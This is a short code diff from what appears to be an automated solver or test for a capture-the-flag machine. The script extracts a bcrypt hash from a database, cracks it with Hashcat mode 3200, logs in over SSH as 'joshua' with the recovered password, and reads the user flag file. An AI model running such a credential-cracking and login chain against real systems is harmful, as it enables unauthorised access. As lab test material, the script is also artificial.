@@ -21,10 +21,10 @@ def main() -> None:
             "the inactive Contact SQLite database did not yield the expected bcrypt hash")
     print("PASS: the inactive Contact SQLite database yielded Joshua's bcrypt hash.", flush=True)
 
-    attack_chain.crack_hash(hash_value)
+    recovered_password = attack_chain.crack_hash(hash_value)
     print("PASS: Hashcat mode 3200 recovered the SSH password.", flush=True)
 
-    client = attack_chain.connect_ssh()
+    client = attack_chain.connect_ssh(recovered_password)
     try:
         output, error, status = attack_chain.ssh_command(client, "cat /home/joshua/user.txt")
         require(status == 0 and output.strip() == attack_chain.USER_FLAG,
